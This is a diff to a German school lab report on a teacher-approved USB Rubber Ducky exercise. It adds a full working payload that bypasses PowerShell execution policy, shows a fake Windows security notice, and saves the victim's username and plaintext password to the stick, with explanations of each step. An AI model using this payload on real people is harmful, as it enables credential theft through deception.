@@ -1,6 +1,6 @@
 Gruppen Mitglieder: Petra Bernroitner, Lisa Hintermaier, Sarah Krottenhammer          
 Fach: ITSE5- Übungen        
-Datum: 09.11.2026, 16.11.2026, 26.11.2026, 27.11.2026         
+Datum: 09.11.2026, 16.11.2026, 26.11.2026, 27.11.2026, 30.11.2026         
 
 ---
 
@@ -38,11 +38,114 @@ Nach dem Anschließen erkannte der Computer das Gerät als Tastatur. Der USB-Sti
 
 ## Ethischer Rahmen (Freigabe, eigene Regeln, Aufklärung der Betroffenen)
 
+### Freigabe             
+Die Erlaubnis haben wir von unseren Labor-Lehrern Herr Matejka und Herr Probst. Diese Freigabe reicht über das ganze Schulnetz, man muss aber bei den externen Seiten bzw. Diensten darauf achten, dass man keine Probleme mit Microsoft bekommt. Die Testumgebung begrenzt sich auf das Labor und darf nicht außerhalb des Schulnetzes sein.         
+ 
+### Eigene Regeln          
+Wir verwenden den Rubber Ducky um Benutzerdaten sowie das Passwort zu lesen. Dabei wird das Passwort von uns gelesen, aber nicht weitergegeben. Dieser Angriff umfasst nur das Ausführen des Power Shell Codes, das gefälschte HTL-Anmelde Fenster und das Spiel. Darüber hinaus sind keine Hintertüren oder dauerhaften Änderungen geplant bzw. programmiert worden.            
+ 
+### Aufklärung der Betroffenen           
+Am Ende des Spiels wird aufgeklärt, dass das ein Test war. Zusätzlich müssen sie herausfinden, wie man das Programm beenden kann. Im Notfall sollen die Schüler den Lehrer um diese Information Fragen. (TaskManager Prozess Kicken)         
+Das Ziel ist es zu sensibilisieren, dass auch in einer gewohnten bzw. "geschützten" Umgebung, jederzeit ein Angriff geschehen kann. Vorbildlich ist es, wenn man immer seinen Rechner und Arbeitsplatz auf USB-Sticks prüft.        
 
 ---
 
 ## Umsetzung: 
-### Architektur des Systems: 
+
+### Umsetzung der Anmeldedaten abfragen
+``` ssh
+REM HTL Braunau - Anmeldedaten abfragen und speichern
+ATTACKMODE HID STORAGE
+ 
+REM Wartezeit (z. B. damit man sich vorher anmelden kann)
+DELAY 60000
+DELAY 60000
+DELAY 60000
+ 
+GUI r
+DELAY 800
+STRING powershell -NoP -ep Bypass
+ENTER
+DELAY 2500
+ 
+REM Fenster maximieren, Titel ändern und versuchen TopMost zu setzen
+STRING try{$host.UI.RawUI.WindowTitle='Systemupdate - Bitte warten, Fenster nicht schliessen'; Add-Type -Name W -Namespace N -MemberDefinition '[DllImport("user32.dll")]public static extern bool ShowWindow(IntPtr h,int c);[DllImport("user32.dll")]public static extern bool SetWindowPos(IntPtr h,IntPtr i,int x,int y,int cx,int cy,uint f);'; $h=(Get-Process -Id $PID).MainWindowHandle; [N.W]::ShowWindow($h,3); [N.W]::SetWindowPos($h,-1,0,0,0,0,3)}catch{}
+ENTER
+DELAY 800
+ 
+REM === Security-Meldung anzeigen ===
+STRING Clear-Host; Write-Host ""; Write-Host " ==============================================================" -ForegroundColor Cyan; Write-Host "      WINDOWS SICHERHEIT - SICHERHEITSPRUEFUNG ERFORDERLICH" -ForegroundColor Yellow; Write-Host " ==============================================================" -ForegroundColor Cyan; Write-Host ""; Write-Host "  Sehr geehrte/r Benutzer/in," -ForegroundColor White; Write-Host ""; Write-Host "  aus Sicherheitsgruenden ist eine erneute Bestaetigung Ihrer" -ForegroundColor White; Write-Host "  HTLBRAUNAU-Anmeldedaten erforderlich." -ForegroundColor White; Write-Host ""; Write-Host "  Diese Pruefung wurde automatisch durch die IT-Sicherheitsrichtlinien" -ForegroundColor Gray; Write-Host "  Ihrer Organisation ausgeloest, um unbefugten Zugriff zu verhindern" -ForegroundColor Gray; Write-Host "  und die Integritaet des Systems sicherzustellen." -ForegroundColor Gray; Write-Host ""; Write-Host "  Bitte geben Sie im naechsten Schritt Ihren Benutzernamen und" -ForegroundColor White; Write-Host "  Ihr Kennwort ein, um den Vorgang abzuschliessen." -ForegroundColor White; Write-Host ""; Write-Host "  Druecken Sie die Eingabetaste, um fortzufahren..." -ForegroundColor Green
+ENTER
+DELAY 500
+ 
+REM === Credentials abfragen und auf dem Ducky speichern ===
+STRING $null = Read-Host; Clear-Host; $d=(Get-Volume -FileSystemLabel DUCKY -EA 0).DriveLetter; if(!$d){$d=(Get-Volume|?{$_.DriveType -eq 'Removable'}|select -First 1).DriveLetter}; $c=Get-Credential -Message 'HTLBRAUNAU Anmeldung'; if($c){"Username: $($c.UserName)`nPassword: $($c.GetNetworkCredential().Password)`nZeit: $(Get-Date)" | Out-File "$d`:\HTL_Creds.txt" -Encoding utf8}
+ENTER
+ 
+REM ============================================================
+REM Hier würde das Spiel starten
+REM (z. B. das vorbereitete Zahlenratespiel aufrufen)
+REM ============================================================
+
+```     
+ 
+### Erklärung:
+Nach dem Einstecken des USB Rubber Duckys wird eine gefälschte Sicherheitsmeldung angezeigt, die Anmeldedaten des Benutzers abgefragt und diese auf dem USB-Stick gespeichert.            
+`REM` ist der Beginn einer Kommentarzeile.           
+           
+```    
+ATTACKMODE HID STORAGE    
+```    
+Durch diesen Befehl wird der Rubber Ducky gleichzeitig als Tastatur und als USB-Speichergerät erkannt. Dadurch kann er Tastatureingaben senden und gleichzeitig Dateien auf dem Stick speichern.      
+ 
+```   
+DELAY 60000     
+...        
+```
+          
+Mit Delay werden mehrere Verzögerungen eingebaut. Dadurch hat der Benutzer Zeit, sich am Computer anzumelden, bevor das eigentliche Skript startet. 
+  
+`` `
+GUI r
+STRING powershell -NoP -ep Bypass
+ENTER
+```   
+Mit der Tastenkombination Windows + R wird das Ausführen-Fenster geöffnet. Anschließend wird PowerShell gestartet.
+(`-NoP` = kein Profil laden und`-ep Bypass` = Execution Policy wird umgangen)
+ 
+```
+try{
+ $host.UI.RawUI.WindowTitle='Systemupdate - Bitte warten, Fenster nicht schliessen'
+ ...
+ ShowWindow(..., 3)       
+ SetWindowPos(..., -1)   
+}catch{}
+```
+Direkt nach dem Start wird das PowerShell-Fenster maximiert, der Fenstertitel geändert und versucht, das Fenster im Vordergrund zu halten. Das hat aber nur so semi funktioniert.
+ 
+```
+Clear-Host
+Write-Host "WINDOWS SICHERHEIT - SICHERHEITSPRUEFUNG ERFORDERLICH" ...
+```
+Es wird eine Meldung angezeigt, die darüber informiert, dass aus Sicherheitsgründen eine erneute Eingabe der HTLBRAUNAU-Anmeldedaten notwendig sei. Am Ende wird der Benutzer aufgefordert, die Eingabetaste zu drücken.
+ 
+```
+$null = Read-Host
+$c = Get-Credential -Message 'HTLBRAUNAU Anmeldung'
+```
+Hier wird auf die Bestätigung und Abfrage der Anmeldedaten gewartet.
+`Read-Host` wartet, bis der Benutzer Enter drückt.
+`Get-Credential` öffnet den Windows-Anmeldedialog. Der Benutzer gibt hier seinen Benutzernamen und sein Passwort selbst ein.  
+ 
+```
+$d = (Get-Volume -FileSystemLabel DUCKY ...).DriveLetter
+...
+"Username: ... Password: ... Zeit: ..." | Out-File "$d`:\HTL_Creds.txt"
+```
+Zuerst wird der Laufwerksbuchstabe des Rubber Duckys ermittelt (über die Bezeichnung „DUCKY“). Dann werden Benutzername, Passwort und Uhrzeit in die Datei HTL_Creds.txt auf dem Stick geschrieben.
+ 
+###KI-Verwendung
+Den Aufbau des Skripts habe ich mir selbst überlegt und die Umsetzung auch zuerst ohne Hilfe versucht. Aufgrund der fremden Syntax bzw. Programmiersprache habe ich dann die KI „Grok“ als Hilfestellung für das richtige Formulieren der Befehle genommen und dabei überprüft, ob die von KI vorgeschlagenen Befehle Sinn machen und an dieser Stelle wirklich passen.
 
 #### Code von Spiel - Lisa: 
   
